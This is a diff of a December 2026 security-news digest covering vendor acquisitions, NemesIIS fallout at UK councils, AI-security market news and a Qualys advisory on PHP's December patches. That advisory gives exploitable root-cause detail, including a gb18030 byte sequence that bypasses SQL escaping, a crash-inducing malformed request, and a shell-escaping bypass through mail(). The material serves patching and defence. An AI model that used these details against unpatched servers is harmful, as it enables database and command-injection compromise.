@@ -1,8 +1,928 @@
-# CI Overwatch digest: 2026-12-18 09:27 PHT
-639 articles, grouped by category. Each article: heading with link, date · source · vendor, evidence, summary, then the full article text.
+# CI Overwatch digest: 2026-12-18 20:28 PHT
+628 articles, grouped by category. Each article: heading with link, date · source · vendor, evidence, summary, then the full article text.
 Evidence flags show where each record came from and how complete it is, not whether the claims are true. first-party = the vendor's or an official body's own feed; press = independent outlet; aggregator = a Google News search result; N sources = distinct feeds covering the story; text = full text saved, excerpt only, or no text saved.
 
-## General Security News (639)
+## General Security News (628)
+### [Palo Alto Networks Confirms Clutch Security Deal Following Reported $500M Talks](https://www.securityweek.com/palo-alto-networks-confirms-clutch-security-deal-following-reported-500m-talks/)
+2026-12-18 · SecurityWeek · Palo Alto Networks
+Evidence: press · single source · full text
+
+> Palo Alto Networks on Thursday announced plans to acquire Clutch Security, an Israeli startup that helps enterprises find AI agents and secure their credentials
+
+Palo Alto Networks on Thursday announced plans to acquire Clutch Security, an Israeli startup that helps enterprises find AI agents and secure their credentials.
+
+Clutch’s platform locates AI agents running on endpoints, in SaaS apps, and in the cloud, and charts how each one links to human, agentic, and non-human identities. According to Palo Alto Networks, it can also stop identity threats in real time and govern these identities end to end.
+
+Clutch’s Identity Lineage Graph helps security teams trace agents’ credentials to their origins, identify associated users, and determine where the credentials are used and what they can access.
+
+“AI agents act through the non-human identities that give them access, and that is where their agency comes from,” said Ofir Har-Chen, Clutch’s co-founder and CEO. “We founded Clutch to give organizations complete visibility and control over that agency.”
+
+“Joining Palo Alto Networks will allow us to pair our discovery and Identity Lineage with the real-time protection inside Prisma AIRS, bringing comprehensive agent security to the world’s largest enterprises,” Har-Chen added.
+
+The integration of Clutch technology with Palo Alto’s AI security platform Prisma AIRS will add ongoing agent discovery, remediation, and identity-focused risk and posture assessment capabilities.
+
+Advertisement. Scroll to continue reading.
+
+Clutch will also integrate with Idira, Palo Alto’s identity security offering, to help customers protect approved agents and root out shadow AI.
+
+The transaction is expected to close in Palo Alto’s fiscal third quarter of 2027, pending the usual closing conditions.
+
+Neither company disclosed the deal’s value. However, reports that surfaced in November, while the two firms were still negotiating, put the price at roughly $500 million.
+
+Founded in 2023, Clutch came out of stealth mode in July 2024 and has raised $28.5 million.
+
+### [AI Used to Recover Shredded Documents](https://www.schneier.com/blog/archives/2026/12/ai-used-to-recover-shredded-documents.html)
+2026-12-18 · Schneier on Security
+Evidence: press · single source · excerpt only
+
+> This technology isn’t new, but now it’s commonly available: 6
+
+This technology isn’t new, but now it’s commonly available:
+
+6.3 astra can reconstruct shredded documents given just an overhead scan of the shreds. i shredded four documents with a cross cut (secure) shredder. they were recovered perfectly in just 20 minutes. it had no prior context on the documents, or even how many!
+
+The way I know this is done is that all the documents are put in a large clear-sided box and blown around, while a strobe-light camera takes photos. That eliminates the step of separating the pieces. I’m sure the model can deal with a few thousand photos as input as well.
+
+### [Three UK councils suffer disruption amid suspected NemesIIS fallout](https://www.theregister.com/security/2026/12/18/three-uk-councils-suffer-disruption-amid-suspected-nemesiis-fallout/5317639)
+2026-12-18 · The Register Security
+Evidence: press · single source · full text
+
+> Only South Cambridgeshire District Council has restored all systems, per a Thursday update, although it warned there may still be delays in council representatives responding to...
+
+Three neighboring Cambridgeshire councils have spent more than a week with disrupted online services after taking systems offline in response to what they describe as a Microsoft cybersecurity incident. Huntingdonshire, South Cambridgeshire, and Cambridge City councils began reporting problems on December 10, and while al three say no personal data was breached, benefits, council tax, planning and housing services were affected. Only South Cambridgeshire District Council has restored all systems, per a Thursday update, although it warned there may still be delays in council representatives responding to queries, owing to a week-long backlog caused by the downtime. Cambridge City Council is still working to restore services including housing repairs, tenancies, leaseholds, and land charges. Huntingdonshire District Council said work is ongoing to restore services related to benefits, business rates systems, and council tax. The disruption has also affected council meetings, which have been pushed back several days. Payment facilities remained operational throughout the week of downtime, both for payments made to the council and those made to residents, although many other council processes were offline. Bin collections were also unaffected in all three council areas. The councils have not publicly identified the vulnerability involved. Notices on their procurement portals reference security updates addressing NemesIIS (CVE-2026-142748) and two other IIS flaws, CVE-2026-105519 and CVE-2026-145705, but those notices do not establish whether the vulnerabilities were exploited against council systems. Offering greater certainty, the e-tendering and procurement portals for all three councils are currently displaying large banners indicating that recent security updates address NemesIIS, as well as two other IIS vulnerabilities, CVE-2026-105519 and CVE-2026-145705. Despite only being disclosed as recently as December 8, NemesIIS already looks set to be one of the more memorable vulnerabilities of the year. NemesIIS was being exploited at scale within hours of disclosure. Attackers subsequently used it to deploy ransomware, while a self-propagating worm automated attacks on vulnerable servers. Bigger and better-resourced organizations have been affected by these exploits, including cybersecurity company Trend Micro and the US Department of Justice. ®
+
+### [Red Hat offers free readiness review to kick-start post-quantum migration](https://www.helpnetsecurity.com/2026/12/18/red-hat-pqc-readiness-review/)
+2026-12-18 · Help Net Security · SentinelOne
+Evidence: press · single source · full text
+
+> Red Hat has announced the global availability of the Post-Quantum Cryptography (PQC) Readiness Review from Red Hat Consulting
+
+Red Hat has announced the global availability of the Post-Quantum Cryptography (PQC) Readiness Review from Red Hat Consulting. This no-cost, expert-led engagement is designed to help organizations evaluate current Red Hat infrastructure and establish a practical path to quantum readiness.
+
+While fault-tolerant quantum computers are still emerging, the risk to enterprise data is already active with “harvest now, decrypt later” activities. Through this attack vector, adversaries can intercept and store encrypted traffic today to decrypt it once quantum capabilities mature.
+
+With U.S. government directives, including guidance from the National Security Agency (NSA), calling for accelerated migration to PQC, organizations must begin modernizing cryptographic foundations across operating systems, middleware, applications and hybrid cloud environments today.
+
+Because cryptography is embedded throughout enterprise infrastructure, transitioning to quantum-resistant standards requires a structured, multi-year effort rather than a single software update. The PQC Readiness Review from Red Hat Consulting enables IT and security leaders to assess their current Red Hat footprint without disrupting existing architectures.
+
+During the engagement, Red Hat specialists collaborate directly with internal teams to evaluate product-level readiness and identify immediate opportunities to use post-quantum cryptography capabilities already available in Red Hat Enterprise Linux, Red Hat OpenShift, and Red Hat Ansible Automation Platform.
+
+Following the review, organizations receive a structured readout featuring:
+
+A baseline inventory of their current Red Hat estate and cryptographic dependencies.
+
+A technical analysis of product-level readiness and supported upgrade paths.
+
+A prioritized migration and upgrade plan tailored to their operational environment.
+
+For organizations requiring deeper execution beyond the initial assessment, Red Hat Consulting supports subsequent phases of PQC adoption through in-place modernization for standard workloads using existing lifecycle workflows, and collaborative, deep-dive workshops for complex or regulated systems. These workshops map dependencies down to the application and protocol level to help organizations develop a cryptographic bill of materials (CBOM), an impact-ranked risk report, a phased modernization roadmap, and an executive summary.
+
+To sustain long-term crypto-agility, Red Hat Consulting is backed by ongoing skill development through Red Hat Training and Certification and proactive guidance from Red Hat Security Technical Account Managers (TAMs). Additionally, Red Hat works alongside IBM to pair open hybrid cloud platform modernization with IBM’s expertise in PQC, quantum-safe technologies for discovering and assessing cryptographic risks and enterprise consulting services.
+
+“Quantum computing threats are no longer a distant theoretical concern, as encrypted data harvested today can already be at risk. This means that transitioning to post-quantum algorithms is now a strategic imperative for business resilience, not just a technological upgrade. The no-cost PQC Readiness Review helps remove the uncertainty of starting quantum-resistant implementations, helping government agencies and enterprises alike better prioritize risks, tap built-in Red Hat platform capabilities and build a sustainable roadmap to quantum readiness without starting over,” said Kevin Sherry, vice president, Red Hat Services, Red Hat.
+
+### [Cybersecurity and AI carry Accenture growth as core demand stays subdued](https://news.google.com/rss/articles/CBMi4gFBVV95cUxQbzdWZ1lnMHVaYjk1TjdveXd3aDU2M3FTMVkyQm14ZWM5YW54OVItTjVzWmRCdmNpYUxyTVZoeVBPWHYyaHZNbFVHTHJtbm5sNUUzeVlGaEJtUkwzYWlXZHBna04xcEpoNUx3X2Mxc3NHcVZnNG9pNzZXZDlWMVZFNElkR1lXSVlVM0xTYlFzc3Brdi0yZmtTNGlvbnRzR2xKUThuLTI5UHI4UTkxaWN6Wk5qYmFrV0JfMnU5NXBycmNQbVVyQnBsaGlXLTBsYTNzNk1VajJId2NWNENLVTRfSUtB0gHnAUFVX3lxTE43QmZSQllBZTFGQjA1d1lNM0dTNzlKTnViWDM0ZkZGemFUQ0pNMjVtaFc0eVFpQVBHUkZEeng1NkZtUkpxbjhIbkRVRDJCQ0txTHNGd0djNWFQMGZhVkI5azF1NnZodXR1OFBoRDE1cS1Wd092d1N5azhtWE5lZFFDSFFHbnVzcy1ldXFwVllDUVBMVllyZXp6SlBJeFdCS21aMmpZRG12bG4wVks3YWdoQUdDb0FueWp6SnJwSE9KUlAyVUZFLTVVM21iakZ1Mkc1RjVkNi1YNV94MmNEVjlvR3ZwcVg4QQ?oc=5)
+2026-12-18 · Google News: Accenture · Accenture
+Evidence: aggregator · aggregator only · no text
+
+### [Upwind positions itself for the next phase of AI security as the market consolidates](https://www.helpnetsecurity.com/2026/12/18/upwind-ai-security/)
+2026-12-18 · Help Net Security
+Evidence: press · single source · full text
+
+> View discovers AI models, agents, frameworks, and non-human identities; Protect provides runtime detection and response for AI-related threats; and Validate tests AI...
+
+The proposed acquisitions of Zenity and Noma are raising an important question for CISOs: As AI security becomes a priority for enterprises, which platforms can keep pace with the technology’s rapid development? While established technology companies are acquiring specialized vendors to strengthen their AI security capabilities, Upwind is pursuing a different strategy: building AI security into its existing cloud security platform.
+
+The distinction matters as organizations move beyond experimenting with generative AI and begin deploying autonomous agents that can access sensitive information, interact with applications, and execute business processes. Securing these environments requires more than protecting individual models. It requires visibility into the infrastructure, identities, permissions, and activities surrounding them.
+
+AI security is becoming a consolidation market
+
+The growing interest in AI security is reflected in recent acquisition activity. On December 3, 2026, F5 announced an agreement to acquire Zenity for approximately $700 million, bringing its AI agent security and governance capabilities into F5’s broader application security platform.
+
+Salesforce is also reportedly negotiating to acquire Noma Security in a transaction valued at approximately $1.6 billion to $1.7 billion, although discussions had not resulted in a completed deal as of December 10.
+
+These developments reflect the strategic value established technology companies place on AI security. However, acquisitions do not automatically solve the challenge of keeping products relevant as AI models, agent frameworks, and attack techniques continue to evolve. For CISOs, the question is increasingly whether a security provider can deliver continuous innovation without creating another disconnected layer of technology.
+
+The growing challenge of securing AI agents
+
+The risks are already appearing in enterprise environments. A Cloud Security Alliance survey published in April 2026 found that 82% of organizations had unknown AI agents operating in their IT environments, while 65% reported experiencing AI agent-related incidents during the previous year.
+
+The consequences included data exposure, reported by 61% of respondents, and operational disruption, reported by 43%. The findings illustrate why traditional security controls may be insufficient when AI agents can independently interact with enterprise systems and exercise permissions granted to them.
+
+The broader technology landscape is also moving quickly. Stanford University’s 2026 AI Index reported 362 documented AI incidents in 2025, compared with 233 in 2024, highlighting the growing gap between AI capabilities and responsible deployment practices.
+
+For security teams, this creates a need to understand not only what AI systems are deployed but also what they can access, how they behave, and whether their activities expose the organization to attack.
+
+Rather than positioning AI security as a standalone product, Upwind is integrating it into its existing Cloud and AI Security Platform. The strategy builds on its runtime-first architecture, which gives security teams visibility into workloads, their behavior, network communications, and potential exposures while they are running.
+
+Its AI security offering is organized around three capabilities: View, Protect, and Validate. View discovers AI models, agents, frameworks, and non-human identities; Protect provides runtime detection and response for AI-related threats; and Validate tests AI environments for exploitable weaknesses, including prompt injection and unsafe agent behavior.
+
+The advantage of this approach is the connection between AI activity and the underlying cloud environment. Security teams can assess AI-related exposures alongside identities, infrastructure, APIs, and runtime behavior instead of relying exclusively on separate AI security tools.
+
+This direction also received independent analyst recognition. KuppingerCole’s December 2026 Leadership Compass for AI Security Posture Management included Upwind among its Overall Leaders, alongside Palo Alto Networks, Wiz, Microsoft, AccuKnox, and Qualys. The report highlights runtime visibility as an increasingly important component of assessing AI security risks.
+
+The competition will be decided by innovation
+
+The AI security market is evolving beyond model protection toward securing entire ecosystems of agents, tools, identities, and infrastructure. OWASP’s 2026 Top 10 for Agentic Applications identifies risks such as agent goal hijacking, tool misuse, identity and privilege abuse, and insecure inter-agent communication.
+
+For CISOs, this means evaluating vendors on more than their current feature sets. They need platforms that can adapt to new AI architectures, identify emerging attack paths, and provide actionable runtime intelligence as enterprise deployments become more complex.
+
+### [Employee Readiness for AI Cyber Threats Falls Short](https://www.infosecurity-magazine.com/news/employee-readiness-ai-threats/)
+2026-12-18 · Infosecurity Magazine
+Evidence: press · single source · full text
+
+> Just 37% of IT leaders believe employees are highly prepared to identify, avoid, and report AI-based cyber-threats, amid growing concern that AI data risks are outpacing...
+
+Just 37% of IT leaders believe employees are highly prepared to identify, avoid, and report AI-based cyber-threats, amid growing concern that AI data risks are outpacing security readiness, a Fortinet report has found.
+
+A third (31%) said that employees struggle to identify AI content and use GenAI tools appropriately, while only 24% feel their employees are extremely well prepared to identify and respond to deepfake or other synthetic media attacks.
+
+Shadow AI-related threats were the most prevalent concerns cited by IT leaders, including:
+
+Employee behavior involving GenAI leading to the inadvertent sharing of sensitive, confidential or proprietary data (40%)
+
+External or customer-facing use of AI content without appropriate review (36%)
+
+Use of AI tools to bypass established security, compliance or approval workflows (36%)
+
+Use of AI-generated outputs without adequate human review or verification (34%)
+
+Despite such concerns, just 53% of organizations trains employees to use GenAI tools properly, a figure unchanged from Fortinet’s 2025 survey.
+
+Organizations Take Action Against the AI Threat
+
+The Fortinet report, dated December 16, found that organizations are taking action to defend themselves against AI-based security threats.
+
+The majority of organizations (96%) have, or are preparing to implement, measures to test and validate the security of deployed AI and LLM tools.
+
+Meanwhile, 73% of firms have a security policy for GenAI apps and AI tools, while 52% have user policies that spell out proper and prohibited use.
+
+However, just 46% of respondents reported feeling very confident that employees consistently follow approved GenAI policies.
+
+The study also revealed that IT leaders are taking steps to adapt security awareness training in light of AI-based risks.
+
+Phishing, smishing and vishing awareness saw the biggest jump in importance among security awareness training topics, up to 36% in 2026 compared to 28% in 2025. Fortinet researchers said this reflects how attackers are moving beyond email and increasing AI-generated voice, text and synthetic media social engineering attempts.
+
+Reporting incidents and suspicious activity was also seen as a bigger priority in changing user behavior, up from 23% to 26%.
+
+The increased threats posed by AI has also strengthened employee perceptions of the importance of security awareness training, according to 90% of respondents.
+
+Most IT leaders (94%) reported fewer intrusions, incidents, or breaches since implementing security awareness training, while 97% agreed that more security awareness would help reduce cyber-attacks.
+
+The Fortinet survey garnered insights from 1850 senior IT security decision makers based in 29 countries.
+
+### [PHP December 2026 Security Release: Root Cause Analysis and Qualys Detection](https://blog.qualys.com/product-tech/2026/12/18/php-december-2026-security-release-root-cause-analysis-and-qualys-detection)
+2026-12-18 · Qualys Blog · Qualys
+Evidence: first-party · single source · full text
+
+> That makes data theft, web defacement, and malware hosting the likely outcomes, and it gives attackers a foothold for moving further into the network
+
+Executive Summary
+
+PHP shipped security releases for every supported branch on December 17, 2026. The new versions are 8.2.37, 8.3.38, 8.4.29, 8.5.14, and 8.6.1, and each one fixes the same 15 CVEs. PHP rated five of them Critical. Two are use-after-free bugs in the Apache module (mod_php). The others are a SQL injection in mysqlnd escaping, a command injection in shell escaping, and memory corruption in the OPcache JIT.
+
+The Cybersecurity and Infrastructure Security Agency (CISA) Known Exploited Vulnerabilities (KEV) catalog (version 2026.12.16) lists none of the 15, and the PHP advisories report no attacks. We’d still treat mod_php servers as urgent. One request can crash a worker, and PHP says it ran commands through one of the mod_php bugs in testing.
+
+Updating is the only complete fix. Patch internet-facing PHP first, starting with Apache mod_php, then restart every PHP worker so the fixed code is the code that runs. Assign an owner and a remediation deadline to every host awaiting an update. This blog covers the fixed versions, the configurations each critical flaw needs, and how Qualys helps you find exposure, prioritize, mitigate before you can patch, and verify the fix.
+
+The same fixed builds also close the other 10 flaws in this release, rated High and Medium. They include denial-of-service bugs in upload cleanup, date handling, and SOAP; memory disclosure in mysqlnd and PDO_Firebird; and a cross-site scripting flaw in PHP-FPM’s sample status page. One update per host closes all 15.
+
+What’s at Risk
+
+PHP runs beneath every application on the host, so well-written application code does not protect against a runtime flaw. The five Critical flaws reach four different targets, and each one depends on a specific deployment or setting.
+
+Apache mod_php servers (CVE-2026-151113 and CVE-2026-150630). Both are use-after-free bugs in the Apache handler. One crafted request can crash a worker, and PHP says it ran commands through CVE-2026-150630 in a test application.
+
+Databases behind PHP applications (CVE-2026-151070). On gb18030 connections, the escaping that many applications rely on leaves a quote unescaped, which opens the database to SQL injection without an account.
+
+The operating system under PHP (CVE-2026-128988). When PHP and the shell read multibyte characters differently, shell escaping fails, and commands run as the PHP or web server user.
+
+Shared PHP-FPM pools with OPcache JIT on (CVE-2026-150691). A process killed mid-compile corrupts the shared cache. Workers keep crashing until PHP restarts, and PHP says the corruption could lead to remote code execution.
+
+A compromised PHP worker holds the database credentials, API keys, and session data of the application it serves, and it can usually write to the web root. That makes data theft, web defacement, and malware hosting the likely outcomes, and it gives attackers a foothold for moving further into the network.
+
+Why This Is Also an Application Security Problem
+
+Most organizations do not run “PHP.” They run WordPress, Drupal, Magento, Laravel, Moodle, phpMyAdmin, Nextcloud, and vendor portals built on it. Application teams often own the PHP runtime, and it ships inside containers, hosting panels, and appliances that host-based patching never touches. Find PHP from the outside, through web application scanning and external attack surface discovery, as well as from the inside, through agent inventory.
+
+End-of-Life PHP Is Exposed Too
+
+PHP’s advisories put every build below the fixed release for each branch in the affected range, including 8.1, 7.x, and older. Every end-of-life PHP installation in your environment is therefore exposed to this release and has no upstream fix.
+
+Affected and Fixed Versions
+
+All 15 advisories provide the same affected range, which is every 8.x build below the fixed release for its branch. For 8.2, the range reads “below 8.2.37,” so it also covers 8.1, 7.x, and older.
+
+Branch
+
+Fixed release
+
+Vulnerable version
+
+8.6
+
+8.6.1
+
+8.6.0
+
+8.5
+
+8.5.14
+
+8.5.13
+
+8.4
+
+8.4.29
+
+8.4.28
+
+8.3
+
+8.3.38
+
+8.3.37
+
+8.2
+
+8.2.37
+
+8.2.36
+
+Linux distributions often patch PHP and keep the old version number. Check your vendor’s notice before you judge a host by its version alone.
+
+PHP 8.1 and older get no upstream fixes. PHP 8.2 reaches end of life on December 31, 2026, so 8.2.37 is its last scheduled security release. Obtain a fixed build from your distribution or support vendor for end-of-life branches, or upgrade to a supported release, and plan 8.2 upgrades now.
+
+After updating, restart PHP-FPM pools, Apache (mod_php), and any long-running PHP workers. Running processes keep the vulnerable code in memory until they restart, and the version php -v reports on the command line may differ from the version serving web requests.
+
+Vulnerability Information
+
+The scores are CVSS v4 base scores from PHP’s advisories, highest first.
+
+CVE
+
+Advisory
+
+Component
+
+Weakness
+
+CVSS v4
+
+CVE-2026-151070
+
+GHSA-2pc2-jj6q-5rph
+
+mysqlnd
+
+CWE-89, CWE-116
+
+9.3 Critical
+
+CVE-2026-150630
+
+GHSA-q3c8-9r63-7m6r
+
+mod_php
+
+CWE-416, CWE-460
+
+9.2 Critical
+
+CVE-2026-128988
+
+GHSA-8w5p-3fr7-83xp
+
+ext/standard
+
+CWE-78
+
+9.2 Critical
+
+CVE-2026-150691
+
+GHSA-72xx-jh52-448m
+
+OPcache JIT
+
+CWE-459, CWE-825
+
+9.2 Critical
+
+CVE-2026-151113
+
+GHSA-6mvj-rw88-vq2q
+
+mod_php
+
+Use after free
+
+Critical (PHP rating)
+
+CVE-2024-8928
+
+GHSA-626f-5vcj-8h2p
+
+Engine
+
+CWE-400, CWE-459
+
+8.7 High
+
+CVE-2026-150185
+
+GHSA-m3cg-vcm6-v2vc
+
+ext/standard
+
+CWE-459, CWE-835
+
+8.7 High
+
+CVE-2026-150739
+
+GHSA-2cjx-4p9f-p5vq
+
+ext/date
+
+CWE-770, CWE-834
+
+8.2 High
+
+CVE-2026-151083
+
+GHSA-588p-2r25-9crr
+
+mysqlnd
+
+CWE-125, CWE-130
+
+6.9 Medium
+
+CVE-2026-151112
+
+GHSA-jh9v-8282-q3w8
+
+PDO_Firebird
+
+CWE-130, CWE-908
+
+6.9 Medium
+
+CVE-2026-151055
+
+GHSA-m3cq-rxj5-32q9
+
+ext/soap
+
+CWE-674
+
+6.9 Medium
+
+CVE-2026-151056
+
+GHSA-2j6r-mvv5-p6pf
+
+ext/soap
+
+CWE-674
+
+6.9 Medium
+
+CVE-2026-150728
+
+GHSA-8mvj-9vcm-2r68
+
+ext/session
+
+CWE-23, CWE-204
+
+6.3 Medium
+
+CVE-2026-150690
+
+GHSA-846w-7xwm-8x7c
+
+OPcache
+
+CWE-362, CWE-843
+
+6.3 Medium
+
+CVE-2026-150387
+
+GHSA-q8fm-p8fx-h6r6
+
+PHP-FPM status.html
+
+CWE-79
+
+5.3 Medium
+
+Root Cause Analysis
+
+These five vulnerabilities present the highest risk to customers:
+
+CVE-2026-151113 (mod_php use-after-free during internal redirects):PHP’s Apache handler fails to distinguish a normal include from an internal redirect that initiates a new PHP request. In vulnerable versions, when Apache redirected a request while PHP was still reading the body, a second PHP request started and shut down inside the first. That shutdown freed the request memory and cleared shared state such as SG(server_context), and the first request went on using both. PHP’s test sends a chunked multipart POST with a bad chunk-size line to a server that uses a PHP page as its 400 error document (ErrorDocument 400 /err.php). One such request kills the worker, leading to a use-after-free condition.
+
+CVE-2026-150630 (mod_php memory corruption after an aborted include):Under mod_php, virtual() and SSI includes run one script inside another. In vulnerable versions, when the inner script aborted on a fatal error, a time limit, or a client disconnect, the outer script kept running. This left shared variables and the VM stack broken. In testing, PHP reproduced crashes, leaked memory, and writes the attacker could steer, and it ran native commands in an app built for the test.
+
+CVE-2026-151070 (mysqlnd SQL injection with gb18030):On a gb18030 connection, mysqlnd’s escaper skipped any lead byte that didn’t start a full character. The input 0x81 0x27 came out as 0x81 0x5C 0x27. MySQL reads 0x81 0x5C as one character, so the quote after it stands alone and closes the string. An attacker with no account can then inject SQL through mysqli_real_escape_string(), PDO::quote(), or the emulated prepared statements PDO uses by default. Server-side prepared statements are safe, and so is every charset other than gb18030.
+
+CVE-2026-128988 (command injection through shell escaping):escapeshellarg() and escapeshellcmd() step over multibyte characters with php_mblen(). PHP says the escaping fails when PHP and the shell read the bytes in different character sets. GBK, GB18030, Big5, Shift_JIS, and EUC-TW trigger it, as does a Windows double-byte code page with UTF-8 mode on. The likely way in is mail() with a fifth argument on a sendmail_path that runs through the shell. A successful attack runs commands as the PHP or web server user, though the CVSS vector rates the attack as hard.
+
+CVE-2026-150691 (JIT memory corruption after a killed compile):PHP’s advisory says a process killed during a JIT compile leaves state behind in the OPcache that workers share. Workers then segfault, and new ones fail the same way until PHP restarts. PHP says the corruption could potentially lead to remote code execution. Its lab saw a leaked address and a jump to an address the client chose, but no commands ran. The vulnerability needs opcache.jit_buffer_size above 0 (the default is 0), workers that share one OPcache, and a process killed mid-compile, which PHP calls FPM’s request_terminate_timeout.
+
+CVE
+
+Root Cause
+
+CVE-2024-8928
+
+Requests that fail during startup leave their upload temp files on disk, and repeats can fill the disk or its inodes
+
+CVE-2026-150185
+
+ZTS threads hang in shell escaping after an earlier request set a multibyte locale
+
+CVE-2026-150739
+
+Timestamps from a request make getTransitions() run until the process dies or a worker sits at full CPU
+
+CVE-2026-151083
+
+mysqlnd reads 1 to 11 bytes past the greeting packet, and a hostile server can recover some of them
+
+CVE-2026-151112
+
+PDO_Firebird returns a BLOB at the length the server announced, with uninitialized heap after the bytes that arrived
+
+CVE-2026-151055
+
+A WSDL attribute that refers to itself crashes SoapClient and SoapServer
+
+CVE-2026-151056
+
+WSDL group references with no depth limit crash SOAP
+
+CVE-2026-150728
+
+With strict mode on, the session files handler builds a path from the raw ID and reveals whether files exist
+
+CVE-2026-150690
+
+Shared OPcache entries read as the wrong type (CWE-362, CWE-843) crash workers
+
+CVE-2026-150387
+
+FPM’s sample status.html writes status values with innerHTML, so markup in a query string runs in the operator’s browser
+
+Which Deployments Need Attention First
+
+Each Critical flaw needs a specific deployment or setting. Use the table to decide where to patch first and what to change on hosts you cannot patch today. Patching remains the only complete fix.
+
+CVE
+
+Exposed when
+
+Lower risk when
+
+Interim step until you patch
+
+CVE-2026-151113 (mod_php)
+
+Apache runs PHP as mod_php and internally redirects a request to a PHP page while PHP is still reading the body, for example, a PHP page set as an ErrorDocument
+
+PHP runs under PHP-FPM or another SAPI
+
+Serve Apache error documents as static files
+
+CVE-2026-150630 (mod_php)
+
+mod_php runs one PHP script inside another through virtual() or SSI includes
+
+No virtual() or SSI includes of PHP scripts
+
+Remove virtual() and SSI includes of PHP scripts
+
+CVE-2026-151070 (mysqlnd)
+
+The connection character set is gb18030 and the application escapes input with mysqli_real_escape_string(), PDO::quote(), or PDO’s default emulated prepares
+
+Any other connection charset, or server-side prepared statements
+
+Switch PDO to server-side prepares (PDO::ATTR_EMULATE_PREPARES = false)
+
+CVE-2026-128988 (shell escaping)
+
+PHP and the shell read bytes in different multibyte charsets (GBK, GB18030, Big5, Shift_JIS, EUC-TW, or a Windows double-byte code page with UTF-8 mode on); the likely path is mail() with a fifth argument
+
+UTF-8 locales throughout; no user input reaches escapeshellarg(), escapeshellcmd(), or mail()’s fifth argument
+
+Keep user input out of mail()’s fifth argument
+
+CVE-2026-150691 (OPcache JIT)
+
+opcache.jit_buffer_size is above 0, workers share one OPcache, and a process is killed mid-compile, for example by FPM’s request_terminate_timeout
+
+JIT is off (opcache.jit_buffer_size = 0, the default)
+
+Set opcache.jit_buffer_size = 0 and restart PHP
+
+Quick Checks on Linux
+
+php -v # CLI version (may differ from the web SAPI) apachectl -M 2>/dev/null | grep -i php # is mod_php loaded? php -i | grep -Ei "opcache.jit|default_charset" grep -Rn "request_terminate_timeout" /etc/php*/ /etc/php-fpm* 2>/dev/null grep -RniE "ErrorDocument.*\.php" /etc/apache2 /etc/httpd 2>/dev/null grep -Rni "gb18030" /var/www --include=*.php # adjust to your web root dpkg -l | grep -E "^ii\s+(php|libapache2-mod-php)" # Debian/Ubuntu rpm -qa | grep -Ei "^php" # RHEL/Amazon Linux/SUSE
+
+Where PHP Runs
+
+Where
+
+What to check
+
+Distro packages (Ubuntu, Debian, RHEL, Amazon Linux, SUSE)
+
+Compare the full package version with the distro advisory. Fixes are backported, so the upstream version number can look older than it is.
+
+Third-party repos (Ondřej Surý PPA, Remi)
+
+Often several PHP versions side by side. Each one needs updating.
+
+Upstream and Windows builds
+
+Windows zips are not in the registry. Use a file system search or a Qualys Deep Scan.
+
+Containers (official PHP images, app images)
+
+Rebuild on the fixed base image. Running containers keep the old binary.
+
+Hosting panels (cPanel EasyApache, Plesk)
+
+Panel-managed builds update on the panel vendor’s schedule, and the panel may run its own PHP.
+
+Appliances and vendor software
+
+Bundled PHP waits for the vendor’s patch.
+
+Exploitation Status
+
+As of publication, the CISA KEV catalog lists none of the 15 CVEs, and PHP’s advisories report no attacks.
+
+Plan as if a working exploit will appear within days. PHP’s advisories describe how its own tests reproduced both mod_php flaws, and for CVE-2026-151113 a single malformed request is enough to crash a worker. Even failed attempts can take mod_php sites offline.
+
+What to Do Now
+
+Patch internet-facing mod_php first. Update to 8.2.37, 8.3.38, 8.4.29, 8.5.14, or 8.6.1, or your distribution’s fixed package, then restart Apache and confirm the served version.
+
+Patch hosts that meet the other Critical conditions next: gb18030 database connections, multibyte shell locales, and PHP-FPM pools with OPcache JIT on.
+
+Apply the interim steps above where you cannot patch today. Set them in server or pool configuration (php_admin_value or php_admin_flag for FPM) so applications cannot override them.
+
+Check backported packages against the distribution advisory. Distributions often backport the fix without changing the upstream version number, so judge each host by the vendor’s notice, not the version alone.
+
+Rebuild containers on fixed base images and redeploy.
+
+Retire or isolate end-of-life PHP, and plan 8.2 upgrades before December 31.
+
+Advice for Risk and Vulnerability Management Teams
+
+Start scoping now. The Qualys CyberSecurity Asset Management (CSAM) queries and existing Qualys Vulnerability Management, Detection and Response (VMDR) detections below find PHP today, alongside the new QIDs.
+
+Count PHP from both sides. Agent inventory and remote detection often disagree. Remote checks find PHP on hosts with no agent, and agents find PHP that is not exposed to the network.
+
+Use the configuration data you already have. QID 48394 reports php.ini values per host. Use it to rank hosts by the settings in the table above.
+
+Watch Apache error logs on unpatched mod_php hosts. Repeated worker segmentation faults can point to attempts against CVE-2026-151113 or CVE-2026-150630.
+
+Do not let “uncommon configuration” set the deadline. Tuned production stacks turn on JIT, multibyte locales, and Apache error documents all the time.
+
+Trust distro advisories over version numbers on backported packages.
+
+Track end-of-life PHP as its own risk. There will be no upstream patch, and 8.2 joins that list on December 31.
+
+How Qualys Can Help
+
+Qualys helps you respond to the December PHP release in four stages: discover and assess exposure, prioritize, and mitigate before patching.
+
+1. Discover and Assess Exposure
+
+Inventory PHP with Qualys CSAM
+
+Qualys CyberSecurity Asset Management (CSAM) shows every asset where PHP is installed, identifies end-of-life versions, and highlights internet-facing assets, so teams can scope remediation in minutes. Run these queries in CSAM > Inventory > Assets and save each as a dynamic tag so new assets join automatically.
+
+All assets with PHP installed
+
+(software: ((name: "php")))
+
+Assets with PHP in the affected range on a supported branch
+
+software:(product: PHP and category: "Programming Languages" and ((update>=8.2.0 and update<=8.2.36) or (update>=8.3.0 and update<=8.3.37) or (update>=8.4.0 and update<=8.4.28) or (update>=8.5.0 and update<=8.5.13) or update: "8.6.0"))
+
+Assets running end-of-life PHP (8.1 and earlier)
+
+((software: (((name: "PHP") AND (version: (*..8.1))))))
+
+End-of-life PHP on your most critical assets
+
+((asset.criticalityScore: [4..*)) AND (software: (((name: "PHP") AND (version: (*..8.1))))))
+
+Distribution packages carry backported fixes, so their version string can look older than it is. Use the CSAM range query to scope upstream and Windows builds, and the distribution QIDs below to confirm Linux packages.
+
+Find Internet-Facing PHP with CSAM External Attack Surface Management
+
+CSAM External Attack Surface Management (EASM) discovers your domains, subdomains, and the internet-facing assets behind them, including ones nobody has registered. Bring those assets into VMDR scanning so the remote PHP detections reach them, and start remediation at the edge.
+
+Find PHP Today with Existing VMDR Detections
+
+Qualys already detects PHP through Information Gathered QIDs that run in authenticated, agent, and remote scans. Search for them in VMDR to find hosts with PHP, including hosts with no agent.
+
+vulnerabilities. vulnerability.qid:[48394,48397,45110,12087,10464]
+
+QID
+
+Title
+
